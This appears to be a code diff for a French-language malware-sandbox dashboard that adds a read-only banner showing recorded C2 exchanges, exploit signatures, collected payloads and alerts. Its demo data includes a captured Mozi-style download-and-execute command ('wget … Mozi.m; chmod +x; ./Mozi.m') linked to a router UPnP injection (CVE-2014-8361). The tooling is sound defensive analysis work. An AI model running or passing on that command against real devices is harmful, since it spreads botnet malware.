@@ -9,7 +9,11 @@
   refondue en « Vivarium en direct » (0.22.0, #4667, maquette « SBX DeviceLab ») : niveaux d'alerte, chaîne d'attaque,
   matrice ATT&CK, alertes détaillées, famille, échanges C2, victime, propositions de permanence et pensionnaire
   (GET /propositions, /pensionnaire ; depuis 0.24.0, #4674, armer/retirer par POST /pensionnaire, appliqué en root,
-  la page n'en affiche que la commande à copier).
+  la page n'en affiche que la commande à copier). Bandeau vivant du pensionnaire (0.26.0, #4677, étape 1) :
+  GET /pensionnaire/vivant, sur DONNÉES ENREGISTRÉES du DERNIER passage (pas de temps réel). RESTITUTION, PAS
+  INTERPRÉTATION : aucun score/verdict/gravité. Regroupé PAR C2 distinct — exploit nommé par signature, commandes
+  LITTÉRALES (relevées, jamais exécutées ⛔), charge liée (collectée sha/taille, ou demandée non collectée) ; plus
+  famille/arch, C2 actifs, état BRUT (vivant/éteint + fraîcheur), alertes textuelles repliables.
   DONNÉES RÉELLES UNIQUEMENT. Lecture (require_lecture) : GET /api/v1/sas-banc/passages, /passages/en-cours,
   /passages/<id>/analyse, /passages/<id>/direct?strace=<n>&sortie=<n> (suite bornée, sondée toutes les 1,5 s pendant un
   passage). Administrateur (require_jwt) : GET /passages/<id>.zip, GET /passages/<id>/flux.pcap et le seul geste,
@@ -163,6 +167,21 @@
   .pension{border:1px solid var(--trait2);border-radius:10px;padding:8px 10px;display:grid;gap:6px}
   .props{display:grid;gap:6px;max-height:360px;overflow:auto}
   .prop{border:1px solid var(--trait);border-radius:10px;padding:6px 10px;display:grid;gap:4px;font-size:.82rem}
+  /* SBX Vivarium : bandeau vivant du pensionnaire (#4677) */
+  .bv{border:1px solid var(--trait2);border-radius:12px;padding:10px 12px;display:grid;gap:8px;background:linear-gradient(160deg,rgba(18,40,78,.6),rgba(8,18,38,.6))}
+  .bv.inerte{opacity:.8}
+  .bv-tete{display:flex;align-items:center;gap:8px 12px;flex-wrap:wrap}
+  .bv-tete .t{font-weight:700;display:flex;align-items:center;gap:6px}
+  .bv-tete .pas{margin-left:0} .bv-tete .pas:last-child{margin-left:auto}
+  .bv-faits{display:flex;flex-wrap:wrap;gap:6px;align-items:center}
+  .bv-ech{display:grid;gap:8px}
+  .bv-c2{border:1px solid var(--trait);border-radius:10px;padding:7px 9px;display:grid;gap:5px;background:rgba(18,40,78,.35)}
+  .bv-e{border:1px solid var(--trait);border-radius:8px;padding:6px 8px;display:grid;gap:4px;font-size:.8rem;background:rgba(8,18,38,.4)}
+  .bv-e .req{overflow-wrap:anywhere}
+  .bv-cmd{border:1px dashed rgba(255,77,94,.55);border-radius:6px;padding:2px 6px;color:var(--rouge);overflow-wrap:anywhere;font-size:.76rem}
+  .bv-charge{font-size:.78rem;color:var(--doux);overflow-wrap:anywhere} .bv-charge.ok{color:var(--texte)}
+  .bv-al .a{display:flex;gap:8px;align-items:baseline;font-size:.78rem;padding:1px 0}
+  .bv-al .a time{color:var(--faible);font-size:.7rem;white-space:nowrap;min-width:72px}
   details.pli{border:1px solid var(--trait);border-radius:12px;background:rgba(10,22,46,.6);min-width:0}
   details.pli>summary{cursor:pointer;list-style:none;padding:10px 12px;display:flex;align-items:center;gap:7px;min-height:44px}
   details.pli>summary::-webkit-details-marker{display:none}
@@ -355,6 +374,7 @@
   <details class="pli">
     <summary><h3><span data-i18n="banc.vv.titre">Vivarium</span> <i id="vvInfo"></i></h3></summary>
     <section class="pan" id="pVivarium">
+      <div class="bv" id="bandeauVivant" hidden></div>
       <div class="pension" id="pension"></div>
       <div class="sous-t"><span data-i18n="banc.vv.propositions">Propositions de permanence</span><span id="vvN"></span></div>
       <div class="props" id="propositions"></div>
@@ -810,10 +830,82 @@
       add(d,l,bd,o);if(!x.arme&&!(q&&q.passage))d.appendChild(boutonPension('armer',x.passage));pr.appendChild(d);});
     plier('propositions',5);
     hauteur();}
-  function vivariumLire(){if(DEMO){VIV={lu:true,pens:null,props:[{t:new Date().toISOString(),passage:'20261208110009-6876f816',arch:'arm',c2:['tcp/5555'],arme:false}]};vivariumRendre();return;}
+  function vivariumLire(){if(DEMO){VIV={lu:true,pens:null,props:[{t:new Date().toISOString(),passage:'20261208110009-6876f816',arch:'arm',c2:['tcp/5555'],arme:false}]};vivariumRendre();bvLire();return;}
     Promise.all([lire('propositions'),lire('pensionnaire')]).then(function(r){
       if(r[0]&&!r[0].__statut){VIV.props=r[0].propositions||[];VIV.lu=true;}
-      if(r[1]&&!r[1].__statut)VIV.pens=r[1].pensionnaire||null;vivariumRendre();}).catch(function(){});}
+      if(r[1]&&!r[1].__statut)VIV.pens=r[1].pensionnaire||null;vivariumRendre();}).catch(function(){});
+    bvLire();}
+
+  // ---------- SBX Vivarium : bandeau vivant du pensionnaire (#4677, étape 1) : sur DONNÉES ENREGISTRÉES ----------
+  // Lecture seule (GET /pensionnaire/vivant). RESTITUTION, PAS INTERPRÉTATION (garde-fou du propriétaire, 11/12) :
+  // on affiche ce qui a été CAPTÉ au DERNIER passage (jamais du temps réel) — exploit nommé par signature, commandes
+  // LITTÉRALES (relevées, jamais exécutées ⛔), nombre de C2, échanges décodés, alertes textuelles horodatées. Aucun
+  // score, aucun verdict, aucune gravité calculée : l'état est brut (vivant/éteint, compteurs, fraîcheur).
+  function bvDest(a){return masque((a.dest||'?')+':'+(a.port!=null?a.port:'?'));}
+  function bvIcone(t){return t==='exploit'?'💥':t==='telechargement'?'⬇':t==='decouverte'?'🔦':'🛰';}
+  function bvAlTexte(a){if(a.type==='exploit')return T("banc.bv.al.exploit","Exploit relevé : {n}",{n:a.nom||'?'});
+    if(a.type==='telechargement')return T("banc.bv.al.tel","Ordre de téléchargement relevé : {c}",{c:masque(a.commande||'')});
+    if(a.type==='decouverte')return T("banc.bv.al.decouverte","Découverte de voisins {d}",{d:bvDest(a)});
+    return T("banc.bv.al.c2","Nouveau C2 {d}",{d:bvDest(a)});}
+  function bvRendre(d){var c=el('bandeauVivant');vide(c);
+    if(!d||!d.present){c.hidden=true;return;}
+    c.hidden=false;var e=d.etat||{vivant:false,c2_actifs:0,echanges_etablis:0};c.className='bv'+(e.vivant?'':' inerte');
+    var tete=h('div','bv-tete');tete.appendChild(h('span','t','🦎 '+T("banc.bv.titre","Bandeau vivant du pensionnaire")));
+    tete.appendChild(h('span','pas '+(d.source==='pensionnaire'?'p-cyan':'p-gris'),d.source==='pensionnaire'?T("banc.bv.src.pens","pensionnaire armé"):T("banc.bv.src.dernier","dernier passage à C2 vivant")));
+    // état BRUT (pas une note) : vivant/éteint, affiché à droite
+    tete.appendChild(h('span','pas '+(e.vivant?'p-cyan':'p-gris'),(e.vivant?'🫀 '+T("banc.bv.vivant","vivant"):'💤 '+T("banc.bv.eteint","éteint"))+' · '+bvAge(e.fraicheur_s)));
+    c.appendChild(tete);
+    c.appendChild(h('div','note',T("banc.bv.dernier","État du DERNIER passage ({t}) — pas de temps réel.",{t:d.horodatage?jour(d.horodatage)+' '+heure(d.horodatage):'—'})));
+    var f=h('div','bv-faits'),fam=d.famille||{};
+    if(fam.nature)f.appendChild(h('span','b',(fam.emoji?fam.emoji+' ':'')+fam.nature+(fam.categorie?' · '+fam.categorie:'')));
+    if(d.arch)f.appendChild(h('span','b',T("banc.bv.arch","arch. {a}",{a:masque(d.arch)})));
+    f.appendChild(h('span','b',T("banc.bv.c2","{n} C2 actif(s)",{n:nb(d.c2_actifs||0)})));
+    f.appendChild(h('span','b',T("banc.bv.etabli","échanges établis : {e}",{e:nb(d.echanges_etablis||0)})));
+    var grp=d.c2||[],ems=[];grp.forEach(function(g){(g.echanges||[]).forEach(function(x){if(x.exploit)ems.push(x.exploit);});});
+    if(ems[0])f.appendChild(h('span','b rouge',T("banc.bv.exploit","Exploit : {n}",{n:ems[0].nom+(ems[0].cve&&ems[0].cve.length?' ('+ems[0].cve.join(', ')+')':'')})));
+    c.appendChild(f);
+    var ordre=null;(d.alertes||[]).forEach(function(a){if(a.type==='telechargement'&&!ordre)ordre=a.commande;});
+    if(ordre){var od=h('div','bv-faits');add(od,h('b',null,T("banc.bv.ordre","Ordre relevé")+' :'),h('span','bv-cmd','⛔ '+masque(ordre)),h('span','note',T("banc.bv.nonexec","non exécuté")));c.appendChild(od);}
+    // Restitution regroupée PAR C2 distinct : échanges décodés + charges liées (collectée ou demandée non collectée).
+    c.appendChild(h('div','sous-t',T("banc.bv.c2titre","Par C2 distinct ({n})",{n:nb(grp.length)})));
+    if(!grp.length)c.appendChild(h('div','vide',T("banc.bv.aucun_ech","Aucun échange C2 décodé.")));
+    var ec=h('div','bv-ech');ec.id='bvEch';
+    grp.forEach(function(g){var gc=h('div','bv-c2');
+      var th=h('div','badges');add(th,h('span','b',bvDest(g)),h('span','b',(g.proto||'tcp')));gc.appendChild(th);
+      (g.echanges||[]).forEach(function(x){var ev=h('div','bv-e');
+        var l1=h('div','req');l1.appendChild(h('span','mono',masque(x.requete||'—')));ev.appendChild(l1);
+        var bd=h('div','badges');bd.appendChild(h('span','b',x.mode==='relais_tor'?T("banc.bv.mode.relais","relais Tor"):T("banc.bv.mode.sim","simulateur")));
+        if(x.exploit)bd.appendChild(h('span','b rouge',(x.exploit.emoji?x.exploit.emoji+' ':'')+x.exploit.nom));
+        ev.appendChild(bd);(x.commandes||[]).forEach(function(cmd){ev.appendChild(h('span','bv-cmd','⛔ '+masque(cmd)));});gc.appendChild(ev);});
+      (g.charges||[]).forEach(function(ch){gc.appendChild(h('div','bv-charge'+(ch.collectee?' ok':''),bvCharge(ch)));});
+      ec.appendChild(gc);});
+    c.appendChild(ec);plier('bvEch',3);
+    if((d.alertes||[]).length){c.appendChild(h('div','sous-t',T("banc.bv.alertes","Flux d'alertes C2")));
+      var al=h('div','bv-al');al.id='bvAl';
+      d.alertes.forEach(function(a){var r=h('div','a');add(r,h('time',null,a.t?jour(a.t)+' '+heure(a.t):'—'),h('span',null,bvIcone(a.type)+' '+bvAlTexte(a)));al.appendChild(r);});
+      c.appendChild(al);plier('bvAl',6);}
+    hauteur();}
+  function bvCharge(ch){var n=masque(ch.nom||'?');
+    if(ch.collectee)return '📦 '+T("banc.bv.charge.ok","ce C2 a demandé {n} → charge collectée {s} ({t})",{n:n,s:(ch.sha256||'?').slice(0,12),t:octets(ch.taille)});
+    return '📭 '+T("banc.bv.charge.non","ce C2 a demandé {n} → non collectée{r}",{n:n,r:ch.statut?' ('+ch.statut+')':''});}
+  function bvAge(s){if(typeof s!=='number'||!isFinite(s)||s<0)return '—';
+    if(s<90)return T("banc.bv.age.s","il y a {n} s",{n:nb(Math.round(s))});
+    if(s<5400)return T("banc.bv.age.min","il y a {n} min",{n:nb(Math.round(s/60))});
+    if(s<172800)return T("banc.bv.age.h","il y a {n} h",{n:nb(Math.round(s/3600))});
+    return T("banc.bv.age.j","il y a {n} j",{n:nb(Math.round(s/86400))});}
+  var BV_DEMO={present:true,source:'pensionnaire',passage:'20261208110009-6876f816',horodatage:'2026-12-08T11:00:09Z',
+    arch:'arm',famille:{nature:'ver',emoji:'🦠',categorie:'routeur'},c2_actifs:3,echanges_etablis:2,echanges_total:1,evolution:null,
+    etat:{vivant:true,c2_actifs:3,echanges_etablis:2,echange_etabli:true,fraicheur_s:720},charges_non_rattachees:[],
+    c2:[{dest:'<ip>',port:52869,proto:'tcp',
+      echanges:[{dest:'<ip>',port:52869,mode:'simulateur',recus:420,envoyes:20,requete:'POST /picsdesc.xml HTTP/1.1',
+        exploit:{id:'realtek-miniigd-picsdesc',nom:'SDK Realtek miniigd — injection SOAP UPnP (picsdesc.xml)',emoji:'📡',cve:['CVE-2014-8361'],nature:'exploit'},
+        commandes:['cd /var/; wget http://<ip>/Mozi.m; chmod +x Mozi.m; ./Mozi.m']}],
+      charges:[{nom:'Mozi.m',demandee:true,collectee:true,statut:'tiree',sha256:'3f1c0ddeadbeef',taille:98304}]}],
+    alertes:[{t:'2026-12-08T11:00:09Z',type:'c2',dest:'<ip>',port:52869},
+      {t:'2026-12-08T11:00:09Z',type:'exploit',nom:'SDK Realtek miniigd — injection SOAP UPnP (picsdesc.xml)',cve:['CVE-2014-8361']},
+      {t:'2026-12-08T11:00:09Z',type:'telechargement',commande:'cd /var/; wget http://<ip>/Mozi.m; chmod +x Mozi.m; ./Mozi.m'}]};
+  function bvLire(){if(DEMO){bvRendre(BV_DEMO);return;}
+    lire('pensionnaire/vivant').then(function(r){if(!r||r.__statut)return;bvRendre(r);}).catch(function(){});}
 
   // ---------- sélection, direct ----------
   function remiseFlux(){ETAT.st={off:0,texte:'',taille:null};ETAT.so={off:0,texte:''};ETAT.c2=null;ETAT.conv=null;}
